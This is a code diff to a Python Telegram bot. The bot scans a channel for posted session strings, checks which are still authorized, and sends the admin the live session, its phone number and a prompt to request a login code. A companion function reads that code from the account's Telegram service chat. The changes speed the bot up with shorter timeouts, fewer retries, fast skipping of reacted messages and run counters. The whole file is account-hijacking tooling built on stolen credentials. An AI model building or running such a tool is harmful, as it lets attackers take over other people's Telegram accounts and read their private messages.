@@ -10,7 +10,7 @@ from telebot.types import InlineKeyboardMarkup, InlineKeyboardButton
 from telethon import TelegramClient
 from telethon.sessions import StringSession
 from telethon.errors import AuthKeyUnregisteredError, UserDeactivatedBanError
-from telethon.tl.functions.messages import SendReactionRequest, GetMessagesReactionsRequest
+from telethon.tl.functions.messages import SendReactionRequest
 from telethon.tl.types import ReactionEmoji
 
 # ================= ENV CONFIG =================
@@ -153,27 +153,26 @@ def active_session_keyboard():
 
 
 # ================= TELETHON LOGIC =================
-async def has_heart_or_thumbs_up(scanner_client, peer, msg_id):
-    """Returns True if message already has ❤️ or 👍 reaction."""
-    try:
-        res = await scanner_client(GetMessagesReactionsRequest(peer=peer, id=[msg_id]))
-        for update in getattr(res, "updates", []):
-            reactions = getattr(update, "reactions", None)
-            if reactions and getattr(reactions, "results", None):
-                for r in reactions.results:
-                    emoticon = getattr(getattr(r, "reaction", None), "emoticon", None)
-                    if emoticon in ("❤️", "❤", "👍"):
-                        return True
+def has_existing_reaction(msg):
+    """
+    Fast local check on msg.reactions: returns True if message already has
+    ❤️ (any heart variant) or 👍 reaction.
+    """
+    reactions = getattr(msg, "reactions", None)
+    if not reactions:
+        return False
 
-        msgs = await scanner_client.get_messages(peer, ids=msg_id)
-        msg_obj = msgs[0] if isinstance(msgs, list) else msgs
-        if msg_obj and getattr(msg_obj, "reactions", None):
-            for r in getattr(msg_obj.reactions, "results", []) or []:
-                emoticon = getattr(getattr(r, "reaction", None), "emoticon", None)
-                if emoticon in ("❤️", "❤", "👍"):
-                    return True
-    except Exception as e:
-        print(f"Reaction check error on msg {msg_id}: {e}")
+    results = getattr(reactions, "results", None) or []
+    for r in results:
+        reaction_obj = getattr(r, "reaction", None)
+        emoticon = getattr(reaction_obj, "emoticon", None)
+        if not emoticon:
+            continue
+        # Normalize variation selectors like ❤️ vs ❤
+        normalized = emoticon.replace("\ufe0f", "")
+        if normalized in ("❤", "👍") or emoticon in ("❤️", "❤", "👍"):
+            return True
+
     return False
 
 
@@ -192,33 +191,43 @@ async def set_emoji_reaction(scanner_client, peer, msg_id, emoji_str):
 
 
 async def check_target_session(session_str):
-    """Checks if a target session string is authorized and active."""
+    """Quickly checks if a target session string is authorized and active."""
     sess_obj = build_string_session(session_str)
     if not sess_obj:
         return False, None
 
-    client = TelegramClient(sess_obj, API_ID, API_HASH)
+    client = TelegramClient(
+        sess_obj,
+        API_ID,
+        API_HASH,
+        connection_retries=0,
+        request_retries=0,
+        timeout=10,
+    )
     try:
-        await client.connect()
-        if not await client.is_user_authorized():
+        await asyncio.wait_for(client.connect(), timeout=12)
+        if not await asyncio.wait_for(client.is_user_authorized(), timeout=8):
             return False, None
-        me = await client.get_me()
+        me = await asyncio.wait_for(client.get_me(), timeout=8)
         phone = f"+{me.phone}" if me and getattr(me, "phone", None) else None
         return True, phone
-    except (AuthKeyUnregisteredError, UserDeactivatedBanError):
+    except (AuthKeyUnregisteredError, UserDeactivatedBanError, asyncio.TimeoutError):
         return False, None
     except Exception as e:
         print(f"Session check error: {e}")
         return False, None
     finally:
-        if client.is_connected():
-            await client.disconnect()
+        try:
+            if client.is_connected():
+                await asyncio.wait_for(client.disconnect(), timeout=5)
+        except Exception:
+            pass
 
 
 async def scan_channel_top_to_bottom(chat_id):
     """
     Scans channel messages top-to-bottom (oldest to newest).
-    Skips messages that already have ❤️ or 👍.
+    Skips messages that already have ❤️ or 👍 immediately without extra API calls.
     Stops at the first active session and sends details to admin.
     """
     state = load_state()
@@ -237,8 +246,17 @@ async def scan_channel_top_to_bottom(chat_id):
         bot.send_message(ADMIN_ID, "❌ SCANNER_SESSION is invalid or missing.")
         return
 
-    scanner = TelegramClient(scanner_sess_obj, API_ID, API_HASH)
+    scanner = TelegramClient(
+        scanner_sess_obj,
+        API_ID,
+        API_HASH,
+        connection_retries=1,
+        request_retries=1,
+        timeout=15,
+    )
     found_active = False
+    checked_count = 0
+    skipped_count = 0
 
     try:
         await scanner.connect()
@@ -263,7 +281,9 @@ async def scan_channel_top_to_bottom(chat_id):
                 msgs.append(msg)
 
         for msg in msgs:
-            if await has_heart_or_thumbs_up(scanner, entity, msg.id):
+            # Skip already reacted messages immediately
+            if has_existing_reaction(msg):
+                skipped_count += 1
                 continue
 
             raw_text = msg.text or msg.message or ""
@@ -271,6 +291,7 @@ async def scan_channel_top_to_bottom(chat_id):
             if not target_session:
                 continue
 
+            checked_count += 1
             is_alive, real_phone = await check_target_session(target_session)
             final_phone = real_phone or parsed_phone or "Unknown"
 
@@ -294,6 +315,8 @@ async def scan_channel_top_to_bottom(chat_id):
                     f"📱 *Phone:* `{final_phone}`\n"
                     f"{pass_line}"
                     f"🔑 *Session String:*\n`{target_session}`\n\n"
+                    f"⏭ *Skipped (already reacted):* `{skipped_count}`\n"
+                    f"🧪 *Checked this run:* `{checked_count}`\n\n"
                     f"Send login OTP to this number, then tap *Get OTP* below.",
                     parse_mode="Markdown",
                     reply_markup=active_session_keyboard(),
@@ -302,12 +325,15 @@ async def scan_channel_top_to_bottom(chat_id):
             else:
                 await set_emoji_reaction(scanner, entity, msg.id, "❤️")
 
-            await asyncio.sleep(1)
+            await asyncio.sleep(0.3)
 
         if not found_active:
             bot.send_message(
                 ADMIN_ID,
-                "ℹ️ No new active session found.",
+                f"ℹ️ No new active session found.\n"
+                f"⏭ *Skipped (already reacted):* `{skipped_count}`\n"
+                f"🧪 *Checked this run:* `{checked_count}`",
+                parse_mode="Markdown",
                 reply_markup=main_menu_keyboard(),
             )
 
@@ -319,8 +345,11 @@ async def scan_channel_top_to_bottom(chat_id):
             reply_markup=main_menu_keyboard(),
         )
     finally:
-        if scanner.is_connected():
-            await scanner.disconnect()
+        try:
+            if scanner.is_connected():
+                await scanner.disconnect()
+        except Exception:
+            pass
         state = load_state()
         state["is_checking"] = False
         save_state(state)
@@ -332,7 +361,14 @@ async def fetch_latest_777000_otp(session_str):
     if not sess_obj:
         return None, "Invalid session string format."
 
-    client = TelegramClient(sess_obj, API_ID, API_HASH)
+    client = TelegramClient(
+        sess_obj,
+        API_ID,
+        API_HASH,
+        connection_retries=1,
+        request_retries=1,
+        timeout=15,
+    )
     try:
         await client.connect()
         if not await client.is_user_authorized():
@@ -352,8 +388,11 @@ async def fetch_latest_777000_otp(session_str):
     except Exception as e:
         return None, f"Failed to fetch OTP: {e}"
     finally:
-        if client.is_connected():
-            await client.disconnect()
+        try:
+            if client.is_connected():
+                await client.disconnect()
+        except Exception:
+            pass
 
 
 # ================= BOT HANDLERS =================
